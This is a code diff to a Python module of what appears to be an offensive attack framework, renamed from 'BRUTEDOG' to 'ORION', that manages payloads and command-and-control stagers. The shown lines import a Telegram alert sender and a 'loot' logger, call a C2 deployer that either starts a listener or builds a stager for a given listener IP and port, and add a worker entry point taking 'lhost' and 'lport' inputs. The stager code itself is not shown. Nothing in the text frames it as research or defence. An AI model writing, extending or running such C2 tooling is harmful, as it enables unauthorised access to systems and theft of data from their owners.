@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-BRUTEDOG v8.8 — PAYLOADS & STAGER MANAGEMENT MODULE
+ORION V1.0 — PAYLOADS & STAGER MANAGEMENT MODULE
 """
 from __future__ import annotations
 
@@ -10,11 +10,13 @@ import socket
 import time
 import json
 import asyncio
+import concurrent.futures
 import base64
 import hashlib
 import platform
 from pathlib import Path
 from datetime import datetime, timezone
+from typing import Any
 
 from modules.telegram_notifier import send_telegram_alert
 from modules.loot_logger import save_session_loot
@@ -192,3 +194,42 @@ async def run_c2_deployer(cognitive_operator=None, listener_ip="10.0.0.5", liste
         await start_apex_listener(listener_ip, listener_port)
     else:
         return await asyncio.to_thread(deploy_c2_stager, listener_ip, listener_port)
+
+
+def _run_coro_sync(coro):
+    try:
+        loop = asyncio.get_running_loop()
+    except RuntimeError:
+        loop = None
+
+    if loop and loop.is_running():
+        with concurrent.futures.ThreadPoolExecutor(max_workers=1) as pool:
+            return pool.submit(asyncio.run, coro).result()
+    return asyncio.run(coro)
+
+
+def run(input_data: dict[str, Any]) -> dict[str, Any]:
+    """ORION worker entry point for payloads."""
+    payload = input_data if isinstance(input_data, dict) else {}
+    listener_ip = str(payload.get("listener_ip") or payload.get("lhost") or "").strip()
+    listener_port = int(payload.get("listener_port") or payload.get("lport") or 4444)
+    listen = bool(payload.get("listen", False))
+
+    if not listener_ip and not bool(payload.get("generate", False)):
+        return {
+            "status": "skipped",
+            "module": "payloads",
+            "reason": "No 'listener_ip' or 'lhost' provided in input_data.",
+        }
+
+    ip = listener_ip or "127.0.0.1"
+    stager_path = _run_coro_sync(
+        run_c2_deployer(listener_ip=ip, listener_port=listener_port, listen=listen)
+    )
+    return {
+        "status": "completed",
+        "module": "payloads",
+        "listener_ip": ip,
+        "listener_port": listener_port,
+        "stager_path": stager_path,
+    }
